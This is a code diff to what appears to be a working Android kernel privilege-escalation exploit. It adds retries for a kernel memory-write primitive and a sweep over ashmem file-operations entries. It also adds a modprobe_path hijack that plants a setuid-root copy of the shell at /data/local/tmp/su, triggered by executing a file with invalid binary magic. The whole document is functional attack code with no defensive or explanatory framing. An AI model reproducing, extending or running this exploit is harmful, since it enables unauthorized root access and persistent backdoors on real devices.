@@ -235,6 +235,31 @@ static int fops_data_alias_deferred;
 static uintptr_t fops_data_alias_deferred_target;
 static uint64_t fops_data_alias_deferred_initial;
 
+/* One punch can be delivered and still come back with the write window closed
+ * (pselect ret=0).  Re-punching the same page is cheap next to re-leaking it,
+ * so retry before treating the slot as failed.  A zero here means nothing was
+ * written, so a repeat cannot double-write. */
+static int fops_punch_slot(size_t slot) {
+#ifdef APP_FOPS_ORACLE_TRIGGER_ATTEMPTS
+  int ok = 0;
+  for (int t = 0; t < APP_FOPS_ORACLE_TRIGGER_ATTEMPTS; t++) {
+    ok = app_trigger_fops_oracle_slot(slot);
+    if (ok) {
+      if (t > 0) {
+        pr_info("fops punch slot=%zu retries=%d/%d ok=1\n", slot, t + 1,
+                APP_FOPS_ORACLE_TRIGGER_ATTEMPTS);
+      }
+      return ok;
+    }
+  }
+  pr_warning("fops punch slot=%zu gave up after %d attempts\n", slot,
+             APP_FOPS_ORACLE_TRIGGER_ATTEMPTS);
+  return ok;
+#else
+  return app_trigger_fops_oracle_slot(slot);
+#endif
+}
+
 static int verify_fops_data_alias_before_production(void) {
   uintptr_t saved_gate_page = p0_gate_page_struct;
   uintptr_t saved_probe_page = p0_probe_page_struct;
@@ -278,6 +303,16 @@ static int verify_fops_data_alias_before_production(void) {
           break;
         }
         prepare_oracle = 0;
+#if defined(APP_FOPS_PROBE_DIAG) && APP_FOPS_PROBE_DIAG
+        if (getenv("RMS_ANCHOR")) {
+          int anchor_fd = open_ashmem_device();
+          if (anchor_fd >= 0) {
+            phys_base_anchor_probe(anchor_fd);
+            phys_base_scan_probe(anchor_fd);
+            close(anchor_fd);
+          }
+        }
+#endif
       }
       page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
       search_batch++;
@@ -297,9 +332,32 @@ static int verify_fops_data_alias_before_production(void) {
         continue;
       }
 
-      int gate_triggered =
-          app_trigger_fops_oracle_slot(P0_ORACLE_GATE_SLOT);
-      int gate_result = gate_triggered
+      int gate_triggered = 0;
+      int gate_result = 0;
+#if defined(APP_FOPS_GATE_VERIFY_ATTEMPTS) && \
+    APP_FOPS_GATE_VERIFY_ATTEMPTS > 1
+      for (int gate_try = 1;
+           gate_try <= APP_FOPS_GATE_VERIFY_ATTEMPTS; gate_try++) {
+        gate_triggered = fops_punch_slot(P0_ORACLE_GATE_SLOT);
+        gate_result = gate_triggered
+            ? verify_p0_pipe_oracle_gate()
+            : 0;
+        pr_info("fops data alias gate try=%d/%d candidate=%s "
+                "fresh=%d/%d triggered=%d result=%d page=%016zx\n",
+                gate_try, APP_FOPS_GATE_VERIFY_ATTEMPTS,
+                names[index], fresh_attempt,
+                APP_FOPS_FRESH_PAGE_ATTEMPTS, gate_triggered,
+                gate_result, page_base);
+        if (gate_result != 0) {
+          break;
+        }
+        if (gate_try < APP_FOPS_GATE_VERIFY_ATTEMPTS) {
+          usleep(80000);
+        }
+      }
+#else
+      gate_triggered = fops_punch_slot(P0_ORACLE_GATE_SLOT);
+      gate_result = gate_triggered
           ? verify_p0_pipe_oracle_gate()
           : 0;
       pr_info("fops data alias gate candidate=%s fresh=%d/%d "
@@ -307,6 +365,7 @@ static int verify_fops_data_alias_before_production(void) {
               names[index], fresh_attempt,
               APP_FOPS_FRESH_PAGE_ATTEMPTS, gate_triggered,
               gate_result, page_base);
+#endif
       if (gate_result == 0) {
         pr_warning("fops data alias reclaim miss candidate=%s "
                    "fresh=%d/%d\n",
@@ -321,13 +380,13 @@ static int verify_fops_data_alias_before_production(void) {
       if (gate_result < 0) {
         pr_error("fops data alias gate changed unexpected pages "
                  "candidate=%s\n", names[index]);
-        app_trigger_fops_oracle_slot(P0_ORACLE_GATE_RESTORE_SLOT);
+        fops_punch_slot(P0_ORACLE_GATE_RESTORE_SLOT);
         abort_verification = 1;
         break;
       }
 
       int alias_triggered =
-          app_trigger_fops_oracle_slot(P0_ORACLE_PROBE_SLOT);
+          fops_punch_slot(P0_ORACLE_PROBE_SLOT);
 #if defined(APP_FOPS_DEFER_ALIAS_READBACK) && \
     APP_FOPS_DEFER_ALIAS_READBACK
       /*
@@ -338,7 +397,7 @@ static int verify_fops_data_alias_before_production(void) {
        */
       int result = alias_triggered ? 1 : 0;
       int gate_restored =
-          app_trigger_fops_oracle_slot(P0_ORACLE_GATE_RESTORE_SLOT);
+          fops_punch_slot(P0_ORACLE_GATE_RESTORE_SLOT);
       if (alias_triggered && gate_restored) {
         fops_data_alias_deferred = 1;
         fops_data_alias_deferred_target = fops_data_probe_addr;
@@ -356,9 +415,9 @@ static int verify_fops_data_alias_before_production(void) {
           ? verify_p0_pipe_data_page(fops_data_probe_addr, expected)
           : 0;
       int gate_restored =
-          app_trigger_fops_oracle_slot(P0_ORACLE_GATE_RESTORE_SLOT);
+          fops_punch_slot(P0_ORACLE_GATE_RESTORE_SLOT);
       int alias_restored = alias_triggered
-          ? app_trigger_fops_oracle_slot(P0_ORACLE_PROBE_RESTORE_SLOT)
+          ? fops_punch_slot(P0_ORACLE_PROBE_RESTORE_SLOT)
           : 0;
       pr_info("fops data alias candidate=%s address=%016zx "
               "expected=%016llx gate=%d triggered=%d result=%d "
@@ -424,6 +483,90 @@ static int verify_fops_data_alias_before_production(void) {
 }
 #endif
 
+#if defined(APP_MODPROBE_HIJACK) && APP_MODPROBE_HIJACK
+static int stage_helper_file(void) {
+  const char *script =
+      "#!/system/bin/sh\n"
+      "id > /data/local/tmp/root-proof.txt\n"
+      "cp /system/bin/sh /data/local/tmp/su 2>>/data/local/tmp/root-proof.txt\n"
+      "chmod 4755 /data/local/tmp/su\n"
+      "echo done >> /data/local/tmp/root-proof.txt\n";
+  int fd = open("/data/local/tmp/x", O_WRONLY | O_CREAT | O_TRUNC, 0755);
+  if (fd < 0) {
+    pr_error("modprobe helper create failed errno=%d\n", errno);
+    return 0;
+  }
+  ssize_t wr = write(fd, script, strlen(script));
+  close(fd);
+  if (wr <= 0) {
+    pr_error("modprobe helper write failed ret=%zd errno=%d\n", wr, errno);
+    return 0;
+  }
+  chmod("/data/local/tmp/x", 0755);
+
+  unsigned char magic[4] = {0xff, 0xff, 0xaa, 0xaa};
+  fd = open("/data/local/tmp/binfmt.bin", O_WRONLY | O_CREAT | O_TRUNC, 0755);
+  if (fd < 0) {
+    pr_error("binfmt file create failed errno=%d\n", errno);
+    return 0;
+  }
+  wr = write(fd, magic, sizeof(magic));
+  close(fd);
+  chmod("/data/local/tmp/binfmt.bin", 0755);
+  return wr == (ssize_t)sizeof(magic);
+}
+
+static void trigger_modprobe(void) {
+  pid_t pid = fork();
+  if (pid == 0) {
+    char *const argv[] = {"/data/local/tmp/binfmt.bin", NULL};
+    char *const envp[] = {NULL};
+    execve(argv[0], argv, envp);
+    _exit(errno);
+  }
+  if (pid > 0) {
+    int status = 0;
+    waitpid(pid, &status, 0);
+    pr_info("modprobe trigger child status=%d exit=%d\n", status,
+            WIFEXITED(status) ? WEXITSTATUS(status) : -1);
+  }
+}
+
+static int run_modprobe_hijack(void) {
+  if (!stage_helper_file()) {
+    return 0;
+  }
+  reset_pipe_attempt();
+  if (!prepare_p0_pipe_oracle()) {
+    pr_error("modprobe hijack pipe oracle preparation failed\n");
+    return 0;
+  }
+  rmg_modprobe_mode = 1;
+  uintptr_t page = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
+  pr_info("modprobe hijack page=%016zx modprobe=%016zx\n", page,
+          data_addr(MODPROBE_PATH_OFF));
+  if (!page) {
+    return 0;
+  }
+  int ok = 1;
+  for (size_t slot = 0; slot < 4; slot++) {
+    /* One punch per bank entry: repeating the same slot has been observed to
+     * take the kernel down once the previous attempt left stale waiter state. */
+    int triggered = app_trigger_fops_oracle_slot(slot);
+    pr_info("modprobe punch slot=%zu ok=%d\n", slot, triggered);
+    if (!triggered) {
+      ok = 0;
+    }
+  }
+  if (!ok) {
+    pr_warning("modprobe hijack incomplete; triggering anyway\n");
+  }
+  trigger_modprobe();
+  sleep(2);
+  return 1;
+}
+#endif
+
 int run_exploit(int argc, char **argv) {
   (void)argc;
   (void)argv;
@@ -457,6 +600,12 @@ int run_exploit(int argc, char **argv) {
              "refusing forced or retained cross-process slide\n");
     return 1;
   }
+#endif
+
+#if defined(APP_MODPROBE_HIJACK) && APP_MODPROBE_HIJACK
+  run_modprobe_hijack();
+  pr_info("modprobe hijack stage finished\n");
+  return 0;
 #endif
 
 #if defined(APP_FOPS_DATA_ALIAS_DIAG_ONLY) && \
@@ -532,14 +681,14 @@ int run_exploit(int argc, char **argv) {
 #endif
 #if defined(APP_FOPS_ORACLE_DIAG_ONLY) && APP_FOPS_ORACLE_DIAG_ONLY
   int fops_oracle_triggered =
-      app_trigger_fops_oracle_slot(P0_ORACLE_GATE_SLOT);
+      fops_punch_slot(P0_ORACLE_GATE_SLOT);
   int fops_oracle_gate =
       fops_oracle_triggered ? verify_p0_pipe_oracle_gate() : 0;
   int fops_oracle_restored = 0;
   if (fops_oracle_gate != 0) {
     app_publish_p0_dirty();
     fops_oracle_restored =
-        app_trigger_fops_oracle_slot(P0_ORACLE_PROBE_SLOT);
+        fops_punch_slot(P0_ORACLE_PROBE_SLOT);
   }
   pr_info("fops-oracle-diag triggered=%d gate=%d restored=%d "
           "page=%016zx object_min=%d delay=%d; stopping before misc_fops\n",
@@ -560,6 +709,22 @@ int run_exploit(int argc, char **argv) {
   const int fops_fresh_page_attempts = 1;
 #endif
 #endif
+#if defined(APP_FOPS_ENTRY_SWEEP) && APP_FOPS_ENTRY_SWEEP
+  /* probe41: the miscdevice that backs /dev/ashmem is not necessarily entry 0
+   * of ashmem_miscs (4 registered entries, 0x50 apart).  Sweep all four fops
+   * slots in one boot instead of burning a boot per guess. */
+  const int fops_sweep_entries = 4;
+#else
+  const int fops_sweep_entries = 1;
+#endif
+  for (int sweep = 0; sweep < fops_sweep_entries; sweep++) {
+  if (atomic_load(&cfi_stage_done)) {
+    break;
+  }
+  rmg_fops_target_delta = (uintptr_t)0x50 * (uintptr_t)sweep;
+  pr_info("fops misc entry sweep=%d delta=%#zx target=%016zx\n",
+          sweep, rmg_fops_target_delta,
+          data_addr(ASHMEM_MISC_FOPS + rmg_fops_target_delta));
   for (int attempt = 1; attempt <= fops_fresh_page_attempts; attempt++) {
     if (attempt != 1) {
       page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
@@ -584,8 +749,16 @@ int run_exploit(int argc, char **argv) {
     if (fops_data_alias_deferred) {
       postwrite_result = verify_p0_pipe_data_page(
           fops_data_alias_deferred_target, fake_fops);
+#if defined(APP_FOPS_SKIP_PROBE_RESTORE) && APP_FOPS_SKIP_PROBE_RESTORE
+      probe_restored = 1;
+      pr_info("fops probe restore skipped (diag)\n");
+#else
       probe_restored =
-          app_trigger_fops_oracle_slot(P0_ORACLE_PROBE_RESTORE_SLOT);
+          fops_punch_slot(P0_ORACLE_PROBE_RESTORE_SLOT);
+#endif
+      pr_info("fops reverify after probe restore=%d\n",
+              verify_p0_pipe_data_page(fops_data_alias_deferred_target,
+                                       fake_fops));
       pr_info("fops postwrite direct read target=%016zx initial=%016llx "
               "want=%016zx result=%d probe_restored=%d triggered=%d\n",
               fops_data_alias_deferred_target,
@@ -622,6 +795,7 @@ int run_exploit(int argc, char **argv) {
     pr_info("app fops clean miss; releasing reclaim state before fresh "
             "page attempt=%d/%d\n",
             attempt, fops_fresh_page_attempts);
+  }
   }
 #else
   start_p0_ref_keeper();
